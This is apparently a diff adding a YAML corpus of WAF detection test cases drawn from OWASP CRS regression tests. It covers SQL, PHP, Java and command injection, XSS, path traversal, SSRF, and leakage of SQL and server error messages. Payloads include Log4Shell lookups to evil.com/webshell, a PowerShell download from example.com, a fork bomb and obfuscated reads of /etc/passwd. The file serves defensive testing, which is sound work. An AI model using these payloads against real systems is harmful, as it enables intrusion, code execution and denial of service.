@@ -1,0 +1,2116 @@
+- leaf: sql-injection-generic
+  name: crs-942100-11
+  place: form
+  param: var
+  payload: sleep(20)
+  notes: corpus 942100-11
+- leaf: sql-injection-generic-aggressive
+  name: crs-942370-7
+  place: form
+  param: var
+  payload: "^'"
+  notes: corpus 942370-7
+- leaf: sql-injection-generic-aggressive
+  name: crs-942330-3
+  place: form
+  param: var
+  payload: "\\x23"
+  notes: corpus 942330-3
+- leaf: sql-injection-operators
+  name: crs-942250-2
+  place: xml
+  payload: "<?xml version=\"1.0\"?><root><a probe=\"EXECUTE IMMEDIATE &quot;\"></a></root>"
+  notes: corpus 942250-2
+- leaf: sql-injection-operators
+  name: crs-942250-1
+  place: query
+  param: var
+  payload: "EXECUTE IMMEDIATE \""
+  notes: corpus 942250-1
+- leaf: sql-injection-function-calls
+  name: crs-942151-4
+  place: form
+  param: "var"
+  payload: ", FIND_IN_SET('22', Category )"
+  notes: corpus 942151-4
+- leaf: sql-injection-function-calls
+  name: crs-942151-41
+  place: form
+  param: pay
+  payload: hex(
+  notes: corpus 942151-41
+- leaf: sql-injection-system-schema-names
+  name: crs-942140-1
+  place: query
+  param: sql_table
+  payload: pg_catalog
+  notes: corpus 942140-1
+- leaf: sql-injection-sql-comments
+  name: crs-942500-3
+  place: form
+  param: "test"
+  payload: "9999 or /*+optimizer hint */ true"
+  notes: corpus 942500-3
+- leaf: sql-injection-sql-comments
+  name: crs-942500-4
+  place: form
+  param: "test"
+  payload: "9999 or /* +optimizer hint */ true"
+  notes: corpus 942500-4
+- leaf: sql-injection-comments-in-json
+  name: crs-942200-3
+  place: form
+  param: '''admin'', ''1'''
+  payload: "'1'"
+  notes: corpus 942200-3
+- leaf: sql-injection-comments-in-json
+  name: crs-942200-1
+  place: form
+  param: ',varname"'
+  payload: somedata
+  notes: corpus 942200-1
+- leaf: sql-injection-backticks
+  name: crs-942510-1
+  place: raw
+  request:
+    method: GET
+    path: /get?`bla`
+  notes: corpus 942510-1
+- leaf: sql-injection-backticks
+  name: crs-942511-2
+  place: raw
+  request:
+    method: GET
+    path: /get?'bla'
+  notes: corpus 942511-2
+- leaf: sql-injection-hex-encoded
+  name: crs-942450-1
+  place: form
+  param: var
+  payload: "\\0xf00dsdfdsa"
+  notes: corpus 942450-1
+- leaf: sql-injection-string-concatenation
+  name: crs-942360-35
+  place: form
+  param: (CONVERT(INT,(SELECT CHAR(113) CHAR(118) CHAR(112) CHAR(113) CHAR(113) (SELECT (CASE WHEN (6557
+  payload: "6557"
+  notes: corpus 942360-35
+- leaf: sql-injection-string-concatenation
+  name: crs-942360-8
+  place: form
+  param: pay
+  payload: "` REGEXP "
+  notes: corpus 942360-8
+- leaf: sql-injection-special-character-density
+  name: crs-942430-1
+  place: form
+  param: "var"
+  payload: "(((((())))))"
+  notes: corpus 942430-1
+- leaf: sql-injection-special-character-density
+  name: crs-942430-6
+  place: form
+  param: var
+  payload: "!@#$%^&*()-="
+  notes: corpus 942430-6
+- leaf: sql-injection-time-based
+  name: crs-942170-2
+  place: query
+  param: var
+  payload: ; sleep(0)
+  notes: corpus 942170-2
+- leaf: sql-injection-time-based
+  name: crs-942160-1
+  place: query
+  param: sql_table
+  payload: sleep(534543)
+  notes: corpus 942160-1
+- leaf: sql-injection-always-true
+  name: crs-942130-2
+  place: query
+  param: a
+  payload: 1=1
+  notes: corpus 942130-2
+- leaf: sql-injection-always-true
+  name: crs-942130-6
+  place: query
+  param: "a"
+  payload: "b,1=1"
+  notes: corpus 942130-6
+- leaf: sql-injection-union-select
+  name: crs-942270-2
+  place: query
+  param: test
+  payload: Xunionselectfrom
+  notes: corpus 942270-2
+- leaf: sql-injection-union-select
+  name: crs-942270-1
+  place: query
+  param: "var"
+  payload: "union select col from"
+  notes: corpus 942270-1
+- leaf: sql-injection-if-statements
+  name: crs-942230-10
+  place: query
+  param: var
+  payload: if(2=
+  notes: corpus 942230-10
+- leaf: sql-injection-if-statements
+  name: crs-942230-4
+  place: query
+  param: "var"
+  payload: " case when condition1 then result1"
+  notes: corpus 942230-4
+- leaf: sql-injection-multiple-statements
+  name: crs-942210-74
+  place: form
+  param: pay
+  payload: 4oR2-
+  notes: corpus 942210-74
+- leaf: sql-injection-query-closers
+  name: crs-942530-1
+  place: raw
+  request:
+    method: POST
+    path: /post
+    headers:
+        - "Content-Type: application/x-www-form-urlencoded"
+    body: "email=admin@juice-sh.op';&password=foo"
+  notes: corpus 942530-1
+- leaf: sql-injection-query-closers
+  name: crs-942530-2
+  place: raw
+  request:
+    method: POST
+    path: /post
+    headers:
+        - "Content-Type: application/xml"
+    body: "<?xml version=\"1.0\"?><root><a probe=\"admin@juice-sh.op';\"></a></root>"
+  notes: corpus 942530-2
+- leaf: sql-injection-overflow-probes
+  name: crs-942220-1
+  place: query
+  param: string_to_convert
+  payload: "4294967296"
+  notes: corpus 942220-1
+- leaf: sql-injection-login-bypass
+  name: crs-942180-2
+  place: query
+  param: var
+  payload: "';"
+  notes: corpus 942180-2
+- leaf: sql-injection-login-bypass
+  name: crs-942540-1
+  place: form
+  param: "email"
+  payload: "admin@juice-sh.op';"
+  notes: corpus 942540-1
+- leaf: sql-injection-quotes-in-text
+  name: crs-942521-1
+  place: form
+  param: var
+  payload: "a'or'a"
+  notes: corpus 942521-1
+- leaf: sql-injection-quotes-in-text
+  name: crs-942521-2
+  place: form
+  param: var
+  payload: "a'or?--"
+  notes: corpus 942521-2
+- leaf: sql-injection-mssql-specific
+  name: crs-942190-49
+  place: form
+  param: q
+  payload: "'x'!='y"
+  notes: corpus 942190-49
+- leaf: sql-injection-mssql-specific
+  name: crs-942240-9
+  place: form
+  param: pay
+  payload: "\";waitfor delay '\n"
+  notes: corpus 942240-9
+- leaf: sql-injection-stored-procedures
+  name: crs-942320-2
+  place: form
+  param: pay
+  payload: "exec (@\n"
+  notes: corpus 942320-2
+- leaf: sql-injection-mongodb-operators
+  name: crs-942290-1
+  place: query
+  param: u_id[$ne]
+  payload: "2"
+  notes: corpus 942290-1
+- leaf: sql-injection-json-operators
+  name: crs-942550-25
+  place: form
+  param: id
+  payload: "OR '[1,2]' ? '1'"
+  notes: corpus 942550-25
+- leaf: sql-injection-scientific-notation
+  name: crs-942560-2
+  place: form
+  param: foo
+  payload: 1.e(ascii)
+  notes: corpus 942560-2
+- leaf: sql-data-leakage-mssql
+  name: crs-951220-2
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: Conversion failed when converting the varchar value 'secret' to data type int."
+  notes: corpus 951220-2
+- leaf: sql-data-leakage-msaccess
+  name: crs-951110-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: [Microsoft][ODBC Microsoft Access Driver] Syntax error (missing operator) in query expression"
+  notes: corpus 951110-1
+- leaf: sql-data-leakage-oracle
+  name: crs-951120-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: SQL Error: ORA-00933: SQL command not properly ended"
+  notes: corpus 951120-1
+- leaf: sql-data-leakage-db2
+  name: crs-951130-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: DB2 SQL Error: SQLCODE=-104, SQLSTATE=42601, SQLERRMC=DECLARE"
+  notes: corpus 951130-1
+- leaf: sql-data-leakage-informix
+  name: crs-951180-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: Exception in thread \"main\" java.sql.SQLException: An illegal character has been found in the statement."
+  notes: corpus 951180-1
+- leaf: sql-data-leakage-sybase
+  name: crs-951260-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: Warning: Sybase: Server message: Changed database context to 'rdhiman'. (severity 10, procedure N/A) in guestfatch.php on line 10"
+  notes: corpus 951260-1
+- leaf: sql-data-leakage-mysql
+  name: crs-951230-3
+  place: response
+  response:
+    body: "Warning: mysql_fetch_assoc(): supplied argument is not a valid MySQL result resource in /path/index.php on line 1"
+  notes: corpus 951230-3
+- leaf: sql-data-leakage-postgres
+  name: crs-951240-2
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: ERROR:  invalid input syntax for integer"
+  notes: corpus 951240-2
+- leaf: sql-data-leakage-postgres
+  name: crs-951240-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: Warning: pg_query(): supplied argument is not a valid PostgreSQL link resource in /var/www/sivusto/handler.php on line 56"
+  notes: corpus 951240-1
+- leaf: sql-data-leakage-sqlite
+  name: crs-951250-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: Warning: SQLite3::query() [sqlite3.query]: 1 values for 2 columns in /mysite/product.php on line 94"
+  notes: corpus 951250-1
+- leaf: sql-data-leakage-firebird
+  name: crs-951150-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: Dynamic SQL Error"
+  notes: corpus 951150-1
+- leaf: sql-data-leakage-frontbase
+  name: crs-951160-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: SQL-status: HY000 [FrontBase Inc.][FrontBase ODBC]Semantic error 217. Datatypes are not comparable or don't match. Semantic error 485. Near: SELECT DISTINCT * FROM SALES WHERE DATE>='2014-04-01';. Semantic error 485. Near: '2014-04-01'. Exception 363. Transaction rollback."
+  notes: corpus 951160-1
+- leaf: sql-data-leakage-hsqldb
+  name: crs-951170-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: at org.hsqldb.jdbc.JDBCDriver.connect(Unknown Source)"
+  notes: corpus 951170-1
+- leaf: sql-data-leakage-ingres
+  name: crs-951190-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: [5000A] [Actian][Ingres ODBC Driver][Ingres]Delimited identifier starting with '' contains no valid characters. (6692) (SQLExecDirectW)"
+  notes: corpus 951190-1
+- leaf: sql-data-leakage-interbase
+  name: crs-951200-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: Unexpected end of command in statement [SELECT * FROM INTO WHERE 'place'='xxxxxxx' AND 'yielddate' BETWEEN '01/11/2012' AND '29/11/2012''']."
+  notes: corpus 951200-1
+- leaf: sql-data-leakage-maxdb
+  name: crs-951210-2
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: Warning: maxdb::query():  -4004 POS(15) Unknown table name:CALCULATE_RETURN [42000]"
+  notes: corpus 951210-2
+- leaf: sql-data-leakage-emc
+  name: crs-951140-1
+  place: response
+  response:
+    body: "[match sql-errors.data]the used select statements have different number of columns[/match]: [DM_QUERY_E_SYNTAX]error:  \"A Parser Error (syntax error) has occurred in the vicinity of:  select * from dm_folder where folder in\""
+  notes: corpus 951140-1
+- leaf: php-injection-open-tags
+  name: crs-933100-29
+  place: query
+  param: foo
+  payload: test<?
+  notes: corpus 933100-29
+- leaf: php-injection-script-upload
+  name: crs-933110-6
+  place: raw
+  request:
+    method: GET
+    path: /upload
+    headers:
+        - "X-Filename: a.phtml"
+  notes: corpus 933110-6
+- leaf: php-injection-config-directives
+  name: crs-933120-8
+  place: form
+  param: var
+  payload: smtp=true
+  notes: corpus 933120-8
+- leaf: php-injection-superglobal-names
+  name: crs-933135-9
+  place: query
+  param: foo
+  payload: "${a}"
+  notes: corpus 933135-9
+- leaf: php-injection-superglobal-names
+  name: crs-933135-2
+  place: query
+  param: foo
+  payload: "$ {'fdf'}"
+  notes: corpus 933135-2
+- leaf: php-injection-stream-wrappers
+  name: crs-933140-1
+  place: form
+  param: var
+  payload: "php://stdout"
+  notes: corpus 933140-1
+- leaf: php-injection-stream-wrappers
+  name: crs-9331200-4
+  place: query
+  param: file
+  payload: "zip://archive.zip"
+  notes: corpus 9331200-4
+- leaf: php-injection-dangerous-functions
+  name: crs-933160-1
+  place: query
+  param: foo
+  payload: chr(123)
+  notes: corpus 933160-1
+- leaf: php-injection-dangerous-functions
+  name: crs-933150-18
+  place: form
+  param: x
+  payload: strrev( )
+  notes: corpus 933150-18
+- leaf: php-injection-suspicious-functions-aggressive
+  name: crs-933151-9
+  place: xml
+  payload: "<?xml version=\"1.0\"?><root><a probe=\"array_diff (\"></a></root>"
+  notes: corpus 933151-9
+- leaf: php-injection-suspicious-functions-aggressive
+  name: crs-933151-1
+  place: path
+  payload: "/get/array_diff%20%28"
+  notes: corpus 933151-1
+- leaf: php-injection-serialized-objects
+  name: crs-933170-1
+  place: query
+  param: foo
+  payload: "O:8:\"stdClass\":0:{}"
+  notes: corpus 933170-1
+- leaf: php-injection-indirect-function-calls
+  name: crs-933180-2
+  place: form
+  param: foo
+  payload: $a(1)
+  notes: corpus 933180-2
+- leaf: php-data-leakage-version-info
+  name: data-file-xpath-object
+  place: response
+  response:
+    body: "A PHP Object cannot be converted to a XPath-string"
+  notes: entry of the data file rule 953100 matches (the corpus has no positive test for 953100)
+- leaf: php-data-leakage-version-info
+  name: data-file-illegal-offset
+  place: response
+  response:
+    body: "Illegal string offset"
+  notes: entry of the data file rule 953100 matches (the corpus has no positive test for 953100)
+- leaf: php-data-leakage-source-code
+  name: crs-953120-3
+  place: response
+  response:
+    body: "<? "
+  notes: corpus 953120-3
+- leaf: php-data-leakage-source-code
+  name: crs-953120-5
+  place: response
+  response:
+    body: "<?= \"Hello World!\n\" =?>"
+  notes: corpus 953120-5
+- leaf: java-injection-class-and-method-names
+  name: crs-944130-2
+  place: form
+  param: com.opensymphony.xwork2
+  payload: test
+  notes: corpus 944130-2
+- leaf: java-injection-struts2-runtime-exec
+  name: crs-944110-1
+  place: form
+  param: test
+  payload: java.Runtime
+  notes: corpus 944110-1
+- leaf: java-injection-serialized-objects
+  name: crs-944120-2
+  place: form
+  param: ProcessBuilder.evil.clonetransformer
+  payload: test
+  notes: corpus 944120-2
+- leaf: java-injection-script-upload
+  name: crs-944140-10
+  place: raw
+  request:
+    method: GET
+    path: /upload
+    headers:
+        - "X-Filename: shell. jsp"
+  notes: corpus 944140-10
+- leaf: java-injection-log4shell
+  name: crs-944150-1
+  place: form
+  param: foo
+  payload: "${jndi:ldap://evil.com/webshell}"
+  notes: corpus 944150-1
+- leaf: java-injection-log4shell
+  name: crs-944150-8
+  place: form
+  param: foo
+  payload: "$\\u007Bjndi:ldap://evil.com/webshell}"
+  notes: corpus 944150-8
+- leaf: java-injection-base64-encoded-keywords
+  name: crs-944300-2
+  place: form
+  param: cnVudGltZQ
+  payload: test
+  notes: corpus 944300-2
+- leaf: java-data-leakage-stack-trace
+  name: crs-952110-6
+  place: response
+  response:
+    body: java.lang.NullPointerException
+  notes: corpus 952110-6
+- leaf: java-data-leakage-stack-trace
+  name: crs-952110-4
+  place: response
+  response:
+    body: "java.net.SocketTimeoutException: Read timed out"
+  notes: corpus 952110-4
+- leaf: ruby-injection-system-calls
+  name: crs-934150-1
+  place: query
+  param: x
+  payload: "Process.spawn(\"id\")"
+  notes: corpus 934150-1
+- leaf: ruby-data-leakage-version-info
+  name: crs-956100-13
+  place: response
+  response:
+    body: "EOFError: end of file reached"
+  notes: corpus 956100-13
+- leaf: ruby-data-leakage-version-info
+  name: crs-956100-8
+  place: response
+  response:
+    body: "ActionController::RoutingError: No route matches [GET] "
+  notes: corpus 956100-8
+- leaf: ruby-data-leakage-source-code
+  name: crs-956110-1
+  place: response
+  response:
+    body: "<% end %>"
+  notes: corpus 956110-1
+- leaf: perl-injection-system-calls
+  name: crs-934140-32
+  place: query
+  param: '@{[getpwuid($>)]}'
+  payload: value
+  notes: corpus 934140-32
+- leaf: iis-data-leakage-install-paths
+  name: crs-954100-1
+  place: response
+  response:
+    body: "C:\\inetpub \n"
+  notes: corpus 954100-1 (reflected body)
+- leaf: iis-data-leakage-install-paths
+  name: crs-954100-2
+  place: response
+  response:
+    body: "C:/inetpub \n"
+  notes: corpus 954100-2 (reflected body)
+- leaf: iis-data-leakage-version-headers
+  name: crs-954120-1
+  place: response
+  response:
+    body: "text=<title>404.14 - URL too long.</title>"
+  notes: corpus 954120-1
+- leaf: iis-data-leakage-version-headers
+  name: crs-954120-2
+  place: response
+  response:
+    body: "text=<title>500.15 - Server error: Direct requests for GLOBAL.ASA are not allowed.</title>"
+  notes: corpus 954120-2
+- leaf: javascript-injection-eval
+  name: crs-934100-10
+  place: query
+  param: foo
+  payload: process.env
+  notes: corpus 934100-10
+- leaf: javascript-infinite-loops
+  name: crs-934160-27
+  place: query
+  param: eval
+  payload: "while(!NaN)"
+  notes: corpus 934160-27
+- leaf: javascript-prototype-pollution
+  name: crs-934130-10
+  place: query
+  param: __proto__[jquery]
+  payload: x
+  notes: corpus 934130-10
+- leaf: cross-site-scripting-script-tags
+  name: crs-941100-6
+  place: form
+  param: foo
+  payload: "<xss onbeforehellfreezes=alerw(1)>"
+  notes: corpus 941100-6
+- leaf: cross-site-scripting-script-tags
+  name: crs-941110-7
+  place: form
+  param: var
+  payload: "＜script ＞alert(1)＜/script＞\n"
+  notes: corpus 941110-7
+- leaf: cross-site-scripting-event-handlers
+  name: crs-941120-24
+  place: header
+  header: Remote-ip
+  payload: "' onselect=alert(1) '"
+  notes: corpus 941120-24
+- leaf: cross-site-scripting-html-attributes
+  name: crs-941170-5
+  place: query
+  param: test
+  payload: " data: , <x>"
+  notes: corpus 941170-5
+- leaf: cross-site-scripting-html-attributes
+  name: crs-941130-20
+  place: form
+  param: var
+  payload: "<input pattern=\"^a regex$\">"
+  notes: corpus 941130-20
+- leaf: cross-site-scripting-html-injection-markers
+  name: crs-941160-3
+  place: form
+  param: "body"
+  payload: "<x onend="
+  notes: corpus 941160-3 (query in the corpus)
+- leaf: cross-site-scripting-html-injection-markers
+  name: crs-941160-13
+  place: query
+  param: foo
+  payload: bar<f o r m
+  notes: corpus 941160-13
+- leaf: cross-site-scripting-suspicious-keywords
+  name: crs-941180-1
+  place: form
+  param: "941180-1"
+  payload: "window.location"
+  notes: corpus 941180-1
+- leaf: cross-site-scripting-suspicious-keywords
+  name: crs-941180-2
+  place: form
+  param: document.cookie
+  payload: 941180-2
+  notes: corpus 941180-2
+- leaf: cross-site-scripting-javascript-urls
+  name: crs-941140-2
+  place: form
+  param: <p style="background:url(javascript:alert(1))">
+  payload: 941140-2
+  notes: corpus 941140-2
+- leaf: cross-site-scripting-javascript-urls
+  name: crs-941140-4
+  place: query
+  param: test
+  payload: "x=x:url(javascript"
+  notes: corpus 941140-4
+- leaf: cross-site-scripting-javascript-keywords
+  name: crs-941390-6
+  place: query
+  param: arg
+  payload: atob()
+  notes: corpus 941390-6
+- leaf: cross-site-scripting-javascript-keywords
+  name: crs-941210-2
+  place: form
+  param: "ja&tab;vascript:\t"
+  payload: 941210-2
+  notes: corpus 941210-2
+- leaf: cross-site-scripting-angular-templates
+  name: crs-941380-1
+  place: query
+  param: user
+  payload: " x {{constructor.constructor('alert(1)')()}} . ff"
+  notes: corpus 941380-1
+- leaf: cross-site-scripting-angular-templates
+  name: crs-941380-2
+  place: raw
+  request:
+    method: POST
+    path: /post
+    headers:
+        - "Content-Type: application/xml"
+    body: "<?xml version=\"1.0\"?><root><a probe=\" x &#x7B;&#x7B;constructor.constructor('alert(1)')()&#x7D;&#x7D; . ff\"></a></root>"
+  notes: corpus 941380-2
+- leaf: cross-site-scripting-encoding-evasion
+  name: crs-941350-1
+  place: query
+  param: id
+  payload: "%2bADw-script%2bAD4-"
+  notes: corpus 941350-1
+- leaf: cross-site-scripting-encoding-evasion
+  name: crs-941310-12
+  place: form
+  param: test
+  payload: "\\xbctest\\xbetest(\\xa2XSS\\xa2)\\xbc/test\\xbe"
+  notes: corpus 941310-12
+- leaf: cross-site-scripting-jsfuck-obfuscation
+  name: crs-941360-3
+  place: form
+  param: a
+  payload: " !![]"
+  notes: corpus 941360-3
+- leaf: cross-site-scripting-internet-explorer
+  name: crs-941200-2
+  place: form
+  param: <v:vmlframe src="foo.com/sup.fml"/>
+  payload: 941200-2
+  notes: corpus 941200-2
+- leaf: cross-site-scripting-internet-explorer
+  name: crs-941240-2
+  place: query
+  param: test
+  payload: <importimplementation=
+  notes: corpus 941240-2
+- leaf: command-injection-unix-commands
+  name: crs-932260-9
+  place: form
+  param: "cmd"
+  payload: "gunzip -c /var/log/sensitive_log_file.gz"
+  notes: corpus 932260-9
+- leaf: command-injection-unix-commands
+  name: crs-932340-1
+  place: query
+  param: arg
+  payload: ;ps
+  notes: corpus 932340-1
+- leaf: command-injection-english-words
+  name: crs-932236-78
+  place: form
+  param: code
+  payload: "visudo\n"
+  notes: corpus 932236-78
+- leaf: command-injection-english-words
+  name: crs-932236-88
+  place: form
+  param: code
+  payload: "shutdown\n"
+  notes: corpus 932236-88
+- leaf: command-injection-shell-substitution
+  name: crs-932270-1
+  place: query
+  param: 932270-1
+  payload: ~+
+  notes: corpus 932270-1
+- leaf: command-injection-shell-substitution
+  name: crs-932130-1
+  place: query
+  param: "932130-1"
+  payload: "$(cmd)"
+  notes: corpus 932130-1
+- leaf: command-injection-shell-aliases
+  name: crs-932175-9
+  place: query
+  param: rce
+  payload: alias a=b
+  notes: corpus 932175-9
+- leaf: command-injection-shell-history
+  name: crs-932330-3
+  place: path
+  payload: "/path/with/!-1!-2"
+  notes: corpus 932330-3
+- leaf: command-injection-shell-history
+  name: crs-932330-1
+  place: query
+  param: rce
+  payload: "!-1!-2"
+  notes: corpus 932330-1
+- leaf: command-injection-brace-expansion
+  name: crs-932280-6
+  place: query
+  param: 932280-6
+  payload: "{id,}"
+  notes: corpus 932280-6
+- leaf: command-injection-brace-expansion
+  name: crs-932280-3
+  place: query
+  param: "932280-3"
+  payload: "{,ip,a}"
+  notes: corpus 932280-3
+- leaf: command-injection-shell-wildcards
+  name: crs-932190-3
+  place: query
+  param: id
+  payload: /???/?s
+  notes: corpus 932190-3
+- leaf: command-injection-shell-wildcards
+  name: crs-932190-1
+  place: query
+  param: id
+  payload: "cat+/et*/*wd"
+  notes: corpus 932190-1
+- leaf: command-injection-evasion-tricks
+  name: crs-932200-16
+  place: form
+  param: cmd
+  payload: "a=/etc&&b=/passwd&&c=cat&&$c $a$b"
+  notes: corpus 932200-16
+- leaf: command-injection-evasion-tricks
+  name: crs-932200-14
+  place: form
+  param: exec
+  payload: "c4=\\ ;c3=t;c2=a;c1=c;a1=/;a2=e;a3=t;a4=c;a5=/;a6=p;a7=a;a8=s;a9=s;a10=w;a11=d;$c1$c2$c3$c4$a1$a2$a3$a4$a5$a6$a7$a8$a9$a10$a11\n"
+  notes: corpus 932200-14
+- leaf: command-injection-fork-bomb
+  name: crs-932390-5
+  place: form
+  param: cmd
+  payload: ":(){:|:&};:"
+  notes: corpus 932390-5
+- leaf: command-injection-shellshock
+  name: crs-932171-2
+  place: query
+  param: arg
+  payload: "() {"
+  notes: corpus 932171-2
+- leaf: command-injection-shellshock
+  name: crs-932170-1
+  place: header
+  header: Test
+  payload: "() {"
+  notes: corpus 932170-1
+- leaf: command-injection-windows-cmd
+  name: crs-932140-147
+  place: query
+  param: foo
+  payload: if a==b foo
+  notes: corpus 932140-147
+- leaf: command-injection-powershell
+  name: crs-932125-1
+  place: query
+  param: cmd
+  payload: ";iwr http://example.com/path/file.ps1"
+  notes: corpus 932125-1
+- leaf: command-injection-powershell
+  name: crs-932120-5
+  place: form
+  param: cmd
+  payload: "powershell C:\\windows\\system32\\notepad.exe"
+  notes: corpus 932120-5
+- leaf: command-injection-sqlite-shell
+  name: crs-932210-4
+  place: raw
+  request:
+    method: GET
+    path: /get?foo=;\n.databases
+  notes: corpus 932210-4
+- leaf: local-file-access-dot-dot-paths
+  name: crs-930110-8
+  place: query
+  param: arg
+  payload: "..\\pineapple"
+  notes: corpus 930110-8
+- leaf: local-file-access-dot-dot-paths
+  name: crs-930100-2
+  place: query
+  param: foo
+  payload: '.../.../WINDOWS/win.ini'
+  notes: corpus 930100-2
+- leaf: local-file-access-os-files
+  name: crs-930120-5
+  place: query
+  param: /sys/class
+  payload: test
+  notes: corpus 930120-5
+- leaf: local-file-access-dotfiles
+  name: crs-930130-5
+  place: path
+  payload: "/@fs/.env"
+  notes: corpus 930130-5
+- leaf: local-file-access-ai-tool-files
+  name: crs-930140-16
+  place: path
+  payload: /.n8n/config
+  notes: corpus 930140-16
+- leaf: remote-file-fetch-ip-urls
+  name: crs-931100-4
+  place: raw
+  request:
+    method: GET
+    path: /get/module/my_prestashop_module/ajax?src=https://2001:41d0:701:1100::29c8/gecko.php
+    headers:
+        - "Referer: http"
+  notes: corpus 931100-4
+- leaf: remote-file-fetch-suspicious-param-names
+  name: crs-931110-1
+  place: raw
+  request:
+    method: GET
+    path: /get/plugins/spamx/BaseAdmin.class.php?_CONF[path]=https://foo.bar
+    headers:
+        - "Referer: http"
+  notes: corpus 931110-1
+- leaf: remote-file-fetch-truncation-trick
+  name: crs-931120-2
+  place: query
+  param: x
+  payload: ftp?
+  notes: corpus 931120-2
+- leaf: remote-file-fetch-external-urls
+  name: crs-931130-2
+  place: query
+  param: x
+  payload: "ftp://foo.bar"
+  notes: corpus 931130-2
+- leaf: outbound-request-forgery-cloud-metadata
+  name: crs-934110-9
+  place: query
+  param: ssrf
+  payload: "http:127.0.0.1"
+  notes: corpus 934110-9
+- leaf: outbound-request-forgery-cloud-metadata
+  name: crs-934190-17
+  place: query
+  param: url
+  payload: "http://localhost/"
+  notes: corpus 934190-17
+- leaf: outbound-request-forgery-internal-addresses
+  name: crs-934190-14
+  place: query
+  param: url
+  payload: lvh.me/
+  notes: corpus 934190-14
+- leaf: outbound-request-forgery-internal-addresses
+  name: crs-934190-2
+  place: query
+  param: "url"
+  payload: "localhost.localdomain/"
+  notes: corpus 934190-2
+- leaf: file-upload-attacks-charset-trick
+  name: crs-922100-1
+  place: raw
+  request:
+    method: POST
+    path: /post
+    headers:
+        - "Content-Type: multipart/form-data; boundary=boundary"
+    body: "--boundary\nContent-disposition: form-data; name=\"_charset_\"\n\nutf-7\n--boundary\nContent-disposition: form-data; name=\"positive\"\nContent-Type: text/plain\n\nLet me see if I can use utf-7.\n--boundary--\n"
+  notes: corpus 922100-1
+- leaf: file-upload-attacks-content-type-trick
+  name: crs-922110-25
+  place: raw
+  request:
+    method: POST
+    path: /
+    headers:
+        - "Content-Type: multipart/form-data; boundary=----WebKitFormBoundary"
+    body: "------WebKitFormBoundary\nContent-Disposition: form-data; name=\"attack\"\nContent-Type: text/plain; charset=euc-jp\n\nattack payload\n------WebKitFormBoundary--\n"
+  notes: corpus 922110-25
+- leaf: file-upload-attacks-deprecated-encoding
+  name: crs-922120-1
+  place: raw
+  request:
+    method: POST
+    path: /post
+    headers:
+        - "Content-Type: multipart/form-data; boundary=boundary"
+    body: "--boundary\nContent-Disposition: form-data; name=\"flavors\"\nContent-Transfer-Encoding: 8bit\nContent-Type: text/plain; charset=utf-7\n\nPineapple. Pizza.\n--boundary--\n"
+  notes: corpus 922120-1
+- leaf: file-upload-limits-executable
+  name: crs-932180-8
+  place: header
+  header: X-Filename
+  payload: mtrr
+  notes: corpus 932180-8
+- leaf: http-compliance-malformed-request-line
+  name: crs-920100-10
+  place: raw
+  request:
+    method: REALLYLONGUNREALMETHOD
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920100-10
+- leaf: http-compliance-malformed-request-line
+  name: crs-920100-14
+  place: raw
+  request:
+    method: '|GET'
+    path: /get
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920100-14
+- leaf: http-compliance-multipart-boundaries
+  name: crs-920121-1
+  place: raw
+  request:
+    method: POST
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Content-Type: multipart/form-data; boundary=--------397236876"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+    body: "----------397236876\nContent-Disposition: form-data; name=\"fileRap\"; filename=\"te;st.txt\"\nContent-Type: text/plain\n\nSome-file-test-here\n----------397236876--\n"
+  notes: corpus 920121-1
+- leaf: http-compliance-multipart-boundaries
+  name: crs-920120-1
+  place: raw
+  request:
+    method: POST
+    path: /
+    bare: true
+    headers:
+        - "Accept-Language: en"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Connection: close"
+        - "Content-Type: multipart/form-data; boundary=--------397236876"
+        - "Host: localhost"
+        - "Referer: http://localhost/"
+        - "User-Agent: OWASP CRS test agent"
+    body: "----------397236876\nContent-Disposition: form-data; name=\"fileRap\"; filename=\"file=.txt\"\nContent-Type: text/plain\n\n555-555-0199@example.com\n----------397236876--\n"
+  notes: corpus 920120-1
+- leaf: http-compliance-get-with-body
+  name: crs-920170-6
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept-Language: en-us,en;q=0.5"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Content-Type: application/x-www-form-urlencoded"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "User-Agent: OWASP CRS test agent"
+    body: abc
+  notes: corpus 920170-6
+- leaf: http-compliance-post-without-length
